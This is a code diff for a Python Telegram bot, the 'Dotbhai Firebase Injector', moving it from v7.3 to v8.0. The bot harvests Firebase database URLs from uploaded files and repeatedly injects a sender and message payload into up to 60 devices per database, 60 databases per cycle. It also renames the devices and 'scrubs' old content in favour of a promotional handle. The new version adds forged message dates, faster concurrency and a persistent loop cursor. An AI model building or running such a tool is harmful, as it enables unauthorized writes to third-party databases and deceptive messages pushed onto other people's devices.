@@ -2,7 +2,7 @@ import asyncio
 import io
 import logging
 import time
-from datetime import datetime
+from datetime import datetime, timezone, timedelta
 
 from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
 from telegram.ext import (
@@ -14,18 +14,21 @@ from config import (
     BOT_TOKEN, OWNER_ID, INJECT_INTERVAL, REPORT_INTERVAL, MAX_FILE_MB,
 )
 from firebase_ops import (
-    FirebaseClient, extract_firebase_urls, extract_urls_from_bytes, make_pin_payload,
+    FirebaseClient, extract_firebase_urls, extract_urls_from_bytes,
+    make_pin_payload, ist_now_str,
 )
 from mongo_db import (
-    init_mongo, get_settings, update_settings_with_history,
+    init_mongo, ensure_indexes, get_settings, update_settings_with_history,
     list_history, restore_history, bulk_add_databases,
-    list_databases, update_db_stats, remove_dead_databases, clear_databases,
-    count_databases,
+    list_databases, list_databases_page, update_db_stats, remove_dead_databases,
+    clear_databases, count_databases, get_loop_cursor, set_loop_cursor,
+    save_send_log, next_log_seq,
 )
 
 logging.basicConfig(level=logging.INFO, format="%(asctime)s | %(levelname)s | %(message)s")
 log = logging.getLogger("dotbhai-bot")
 
+IST = timezone(timedelta(hours=5, minutes=30))
 fb = FirebaseClient()
 
 _loop_running = False
@@ -34,7 +37,6 @@ _loop_lock = asyncio.Lock()
 _inject_lock = asyncio.Lock()
 
 CHECK_HEADER = "CHECK BY - @FREEOTPPANNELS 🔥\n"
-_cycle_cursor = 0
 
 
 def is_owner(update: Update) -> bool:
@@ -56,11 +58,12 @@ def main_menu_kb():
         [InlineKeyboardButton("✏️ Set Device Name", callback_data="set_name"),
          InlineKeyboardButton("✏️ Set Sender", callback_data="set_sender")],
         [InlineKeyboardButton("✏️ Set Message", callback_data="set_msg"),
-         InlineKeyboardButton("⏱ Set Interval", callback_data="set_interval")],
-        [InlineKeyboardButton("📜 History", callback_data="history"),
-         InlineKeyboardButton("❌ Cancel Change", callback_data="cancel_change")],
-        [InlineKeyboardButton("🧹 Prune Dead DBs", callback_data="prune"),
-         InlineKeyboardButton("🗑 Clear All DBs", callback_data="clear_dbs")],
+         InlineKeyboardButton("📅 Set Message Date", callback_data="set_date")],
+        [InlineKeyboardButton("⏱ Set Interval", callback_data="set_interval"),
+         InlineKeyboardButton("📜 History", callback_data="history")],
+        [InlineKeyboardButton("❌ Cancel Change", callback_data="cancel_change"),
+         InlineKeyboardButton("🧹 Prune Dead DBs", callback_data="prune")],
+        [InlineKeyboardButton("🗑 Clear All DBs", callback_data="clear_dbs")],
     ]
     return InlineKeyboardMarkup(kb)
 
@@ -110,14 +113,15 @@ async def send_checker_file(bot, chat_id: int, urls: list[str], caption: str):
 
 async def inject_batch(dbs_batch, app=None):
     s = await get_settings()
-    payload = make_pin_payload(s["sender"], s["message"])
+    payload = make_pin_payload(s["sender"], s["message"], s.get("custom_date") or None)
     new_name = s["device_name"]
 
     total_dev = 0
     total_ok = 0
     lines = []
+    log_entries = []
 
-    sem_db = asyncio.Semaphore(10)
+    sem_db = asyncio.Semaphore(20)
 
     async def handle_db(db):
         nonlocal total_dev, total_ok
@@ -126,8 +130,8 @@ async def inject_batch(dbs_batch, app=None):
         async with sem_db:
             try:
                 r = await asyncio.wait_for(
-                    fb.process_db(url, auth, payload, new_name, max_devices=80),
-                    timeout=12.0,
+                    fb.process_db(url, auth, payload, new_name, max_devices=60),
+                    timeout=9.0,
                 )
             except asyncio.TimeoutError:
                 r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": "timeout"}
@@ -135,66 +139,74 @@ async def inject_batch(dbs_batch, app=None):
                 r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": str(e)}
 
         if not r["ok"]:
-            lines.append(f"• {short(url)} — ⚠ skipped (timeout/locked)")
             return
 
         st = r.get("stats") or {}
         await update_db_stats(url, st, True)
         total_dev += r["devices"]
         total_ok += r["success"]
-        lines.append(
-            f"• {short(url)} — sent {r['success']}/{r['devices']} "
-            f"(T:{st.get('total',0)} O:{st.get('online',0)} F:{st.get('offline',0)})"
-        )
+        seq = await next_log_seq()
+        await save_send_log(seq, url, st, r["success"], r["devices"], new_name)
 
-        if r["success"] > 0 and OWNER_ID and app:
-            now = datetime.now().strftime("%d-%m-%Y %H:%M:%S")
-            logtxt = (
-                f"📋 <b>SEND LOG — {now}</b>\n\n"
-                f"<b>URL:</b> {url}\n"
-                f"<b>TOTAL DEVICE:</b> {st.get('total',0)} | "
-                f"<b>ONLINE:</b> {st.get('online',0)} | "
-                f"<b>OFFLINE:</b> {st.get('offline',0)}\n"
-                f"<b>SENT:</b> {r['success']}/{r['devices']} (this cycle)\n"
-                f"<b>Device Name:</b> <code>{new_name}</code>"
+        entry = (
+            f"#{seq} <b>URL:</b> {url}\n"
+            f"👥 T:{st.get('total',0)} | 🟢 O:{st.get('online',0)} | 🔴 F:{st.get('offline',0)}\n"
+            f"📤 SENT: {r['success']}/{r['devices']}"
+        )
+        log_entries.append((seq, entry))
+
+    await asyncio.gather(*(handle_db(db) for db in dbs_batch))
+
+    # chunk logs into groups of 10 per Telegram message
+    log_entries.sort(key=lambda x: x[0])
+    if log_entries and OWNER_ID and app:
+        ts_str = ist_now_str()
+        for i in range(0, len(log_entries), 10):
+            chunk = log_entries[i:i + 10]
+            body = "\n\n".join(e[1] for e in chunk)
+            msg = (
+                f"📋 <b>SEND LOGS — {ts_str}</b>\n"
+                f"<b>Message Date:</b> <code>{s.get('custom_date') or 'AUTO 24-47h'}</code>\n"
+                f"<b>Device Name:</b> <code>{new_name}</code>\n\n"
+                + body
             )
             try:
-                await app.bot.send_message(OWNER_ID, logtxt, parse_mode="HTML")
+                await app.bot.send_message(OWNER_ID, msg[:4000], parse_mode="HTML")
+                await asyncio.sleep(0.3)
             except Exception:
                 pass
 
-    await asyncio.gather(*(handle_db(db) for db in dbs_batch))
-    return (
-        f"✅ Batch done — {total_ok}/{total_dev} devices updated\n" + "\n".join(lines)
-    )
+    return f"✅ Batch done — {total_ok}/{total_dev} devices updated ({len(log_entries)} DBs)"
 
 
 async def inject_all_once(notify_dead: bool = False, app=None, only_new_urls: list[str] | None = None):
-    global _cycle_cursor
     if _inject_lock.locked():
         return "⏳ Previous cycle still running — skipped."
     async with _inject_lock:
-        dbs = await list_databases(working_only=False)
-        if not dbs:
-            return "No databases to process."
+        total_dbs = await count_databases()
+        if total_dbs == 0:
+            return "No databases saved."
 
         if only_new_urls:
             url_set = set(only_new_urls)
-            dbs = [d for d in dbs if d["url"] in url_set]
-
-        if not dbs:
-            return "No matching DBs."
-
-        batch_size = 40
-        if len(dbs) <= batch_size:
-            batch = dbs
+            dbs = [d for d in await list_databases() if d["url"] in url_set]
+            batch = dbs[:60]
         else:
-            if _cycle_cursor >= len(dbs):
-                _cycle_cursor = 0
-            batch = dbs[_cycle_cursor:_cycle_cursor + batch_size]
-            _cycle_cursor += batch_size
-            if _cycle_cursor >= len(dbs):
-                _cycle_cursor = 0
+            cursor = await get_loop_cursor()
+            if cursor >= total_dbs:
+                cursor = 0
+            batch = await list_databases_page(skip=cursor, limit=60)
+            if not batch:
+                await set_loop_cursor(0)
+                batch = await list_databases_page(skip=0, limit=60)
+                cursor = 0
+            next_cursor = cursor + len(batch)
+            if next_cursor >= total_dbs:
+                next_cursor = 0
+            await set_loop_cursor(next_cursor)
+
+        if not batch:
+            return "No databases in current page."
 
         return await inject_batch(batch, app=app)
 
@@ -286,13 +298,16 @@ async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         )
     s = await get_settings()
     count = await count_databases()
+    cursor = await get_loop_cursor()
     text = (
-        "🤖 <b>Dotbhai Firebase Injector v7.3 — Owner Panel</b>\n\n"
+        f"🤖 <b>Dotbhai Firebase Injector v8.0 — Owner Panel</b>\n"
+        f"🕒 {ist_now_str()}\n\n"
         f"Saved DBs: <b>{count}</b>\n"
+        f"Loop cursor: <b>{cursor}</b>\n"
         f"Loop interval: <b>{s['interval']}s</b> (Auto-loop ON)\n"
-        f"Hourly report: <b>{REPORT_INTERVAL // 60} min</b>\n"
-        "Batch size: 40 DBs / cycle | max 80 devices / DB / cycle\n"
-        "Nuclear scrub: ANY old name/link/message → @FREEOTPPANNELS 🔥"
+        f"Custom Date: <b>{s.get('custom_date') or 'AUTO 24-47h'}</b>\n"
+        f"Batch: 60 DBs/cycle | 60 devices/DB | logs 10/msg\n"
+        f"Nuclear scrub → @FREEOTPPANNELS 🔥"
     )
     await update.message.reply_text(text, reply_markup=main_menu_kb(), parse_mode="HTML")
 
@@ -349,6 +364,19 @@ async def handle_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             ctx.user_data.pop("pending", None)
             return await update.message.reply_text(
                 "✅ Message updated (old saved in history).", reply_markup=main_menu_kb()
+            )
+        if mode == "set_date":
+            val = text.strip()
+            if val.lower() == "auto":
+                await update_settings_with_history({"custom_date": ""})
+                ctx.user_data.pop("pending", None)
+                return await update.message.reply_text(
+                    "✅ Date set to AUTO (24-47h future).", reply_markup=main_menu_kb()
+                )
+            await update_settings_with_history({"custom_date": val})
+            ctx.user_data.pop("pending", None)
+            return await update.message.reply_text(
+                f"✅ Message date set to: <code>{val}</code>", parse_mode="HTML", reply_markup=main_menu_kb()
             )
         if mode == "set_interval":
             try:
@@ -503,18 +531,19 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             return
 
         if data == "list_dbs":
-            dbs = await list_databases(working_only=False)
+            dbs = await list_databases(limit=200)
+            total = await count_databases()
             if not dbs:
                 return await q.message.reply_text("No DBs saved.")
             lines = []
-            for d in dbs[:200]:
+            for d in dbs:
                 st = d.get("stats") or {}
                 tot = st.get("total", 0)
                 onl = st.get("online", 0)
                 off = st.get("offline", 0)
                 icon = "✅" if tot > 0 else "⚪"
                 lines.append(f"{icon} {d['url']} T:{tot} O:{onl} F:{off}")
-            await q.message.reply_text((f"📋 DBs ({len(dbs)}):\n" + "\n".join(lines))[:4000])
+            await q.message.reply_text((f"📋 DBs (showing 200 of {total}):\n" + "\n".join(lines))[:4000])
             return
 
         if data == "set_name":
@@ -531,6 +560,12 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             ctx.user_data["pending"] = "set_msg"
             return await q.message.reply_text(
                 "Send new message body (or cancel):", reply_markup=cancel_kb()
+            )
+        if data == "set_date":
+            ctx.user_data["pending"] = "set_date"
+            return await q.message.reply_text(
+                "Send date like:\n29-12-2026\nor 29-12-2026 06:30 am\nor send AUTO for random 24-47h",
+                reply_markup=cancel_kb()
             )
         if data == "set_interval":
             ctx.user_data["pending"] = "set_interval"
@@ -588,12 +623,12 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
         if data == "stats":
             async def _bg_stats():
-                dbs = await list_databases(working_only=True)
+                dbs = await list_databases(working_only=True, limit=100)
                 if not dbs:
                     await ctx.application.bot.send_message(q.message.chat_id, "No working DBs.")
                     return
                 lines = []
-                for db in dbs[:100]:
+                for db in dbs:
                     st = db.get("stats") or {}
                     lines.append(
                         f"{short(db['url'])}: T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)}"
@@ -615,7 +650,7 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         if data == "prune":
             await q.edit_message_text("🧹 Pruning dead DBs...", reply_markup=main_menu_kb())
             async def _bg_prune():
-                dbs = await list_databases(working_only=False)
+                dbs = await list_databases()
                 dead = []
                 for db in dbs:
                     disc = await fb.discover_devices(db["url"], db.get("auth"))
@@ -639,6 +674,7 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
         if data == "clear_dbs":
             await clear_databases()
+            await set_loop_cursor(0)
             await q.edit_message_text("🗑 All DBs cleared.", reply_markup=main_menu_kb())
             return
     except Exception as e:
@@ -652,6 +688,7 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 async def on_startup(app: Application):
     global _loop_running, _loop_task
     init_mongo()
+    await ensure_indexes()
     await get_settings()
     app.create_task(hourly_report_loop(app))
     async with _loop_lock:
@@ -672,7 +709,7 @@ def main():
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
     app.add_handler(CallbackQueryHandler(button))
 
-    log.info("Dotbhai bot v7.3 booting...")
+    log.info("Dotbhai bot v8.0 booting...")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 
